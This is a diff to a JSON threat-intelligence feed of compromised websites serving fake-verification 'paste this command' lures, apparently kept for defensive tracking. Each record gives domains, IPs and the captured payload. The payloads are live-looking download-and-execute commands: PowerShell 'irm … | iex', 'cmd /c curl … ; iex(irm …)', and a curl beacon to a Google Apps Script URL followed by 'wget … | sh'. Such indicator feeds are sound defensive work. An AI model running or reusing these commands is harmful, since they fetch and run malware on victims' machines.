@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "designsister.com.au",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/3391307b41b6502c"
+    ],
+    "IP": [
+      "27.50.67.245"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/3391307b41b6502c'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/3391307b41b6502c"
+    ],
+    "ReportId": "cmxfi7x3801a20omlob76oifw",
+    "ScannedAt": "2026-12-09T02:23:42.197000+00:00"
+  },
+  {
     "UrlDomain": "leelabarani.com",
     "DeliveryUrl": [
       "cloflare-codes.beer",
@@ -1209,108 +1228,5 @@
     ],
     "ReportId": "cmxe40saz049i0omlqi1tk1fl",
     "ScannedAt": "2026-12-08T02:58:28.635000+00:00"
-  },
-  {
-    "UrlDomain": "avcilartasimacilik.cyou",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe2pq16044a0omlpld1e313",
-    "ScannedAt": "2026-12-08T02:21:52.851000+00:00"
-  },
-  {
-    "UrlDomain": "samsunevdennakliyateve.com.tr",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "172.67.136.91"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe2lcil041c0omlwkuetxue",
-    "ScannedAt": "2026-12-08T02:18:28.683000+00:00"
-  },
-  {
-    "UrlDomain": "moveaward.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "script.google.com",
-      "script-six-tawny.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "141.138.169.219"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=4d1a45a0-b629-4f02-a1da-661363b5cc68&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmoveaward[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T02%3A17%3A40.182Z&lastShellAt=2026-12-08T02%3A17%3A40.182Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmxe2kljd040b0omllqupr6vt",
-    "ScannedAt": "2026-12-08T02:17:53.720000+00:00"
-  },
-  {
-    "UrlDomain": "kecioren-haber.cyou",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "104.21.7.16"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe22qa003z80omlie2y8oxg",
-    "ScannedAt": "2026-12-08T02:04:00.090000+00:00"
   }
 ]
